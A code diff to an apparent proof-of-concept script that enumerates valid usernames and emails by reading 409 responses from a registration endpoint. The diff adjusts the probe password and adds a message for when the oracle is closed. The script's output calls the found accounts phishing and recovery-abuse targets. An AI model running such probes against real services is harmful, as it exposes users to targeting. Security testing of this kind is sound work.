@@ -47,7 +47,7 @@ def probe_username(name):
     """
     r = requests.post(
         f"{BASE}/register",
-        json={"username": name, "email": f"probe_{name}_zzz@nope.invalid", "password": "x"},
+        json={"username": name, "email": f"probe_{name}_zzz@nope.invalid", "password": "probe-password-long-enough"},
     )
     if r.status_code == 409 and "username" in r.text:
         return "EXISTS"
@@ -64,7 +64,7 @@ def probe_email(addr):
     """
     r = requests.post(
         f"{BASE}/register",
-        json={"username": f"probe_zzz_{addr}", "email": addr, "password": "x"},
+        json={"username": f"probe_zzz_{addr}", "email": addr, "password": "probe-password-long-enough"},
     )
     if r.status_code == 409 and "email" in r.text:
         return "EXISTS"
@@ -96,10 +96,14 @@ def main():
             found_emails.append(addr)
 
     print("\n" + "-" * 68)
-    print("[+] ATTACKER GAIN - confirmed valid accounts (no auth needed):")
-    print(f"    usernames that exist: {found_users}")
-    print(f"    emails that exist:    {found_emails}")
-    print("[+] These are now targets for phishing and recovery abuse (attack #3).")
+    if found_users or found_emails:
+        print("[+] ATTACKER GAIN - confirmed valid accounts (no auth needed):")
+        print(f"    usernames that exist: {found_users}")
+        print(f"    emails that exist:    {found_emails}")
+        print("[+] These are now targets for phishing and recovery abuse (attack #3).")
+    else:
+        print("[-] No account confirmed from the response - status/body oracle is closed.")
+        print("    (Timing and inbox side channels: attack_enumeration_side_channels.py)")
     print("-" * 68)
 
 
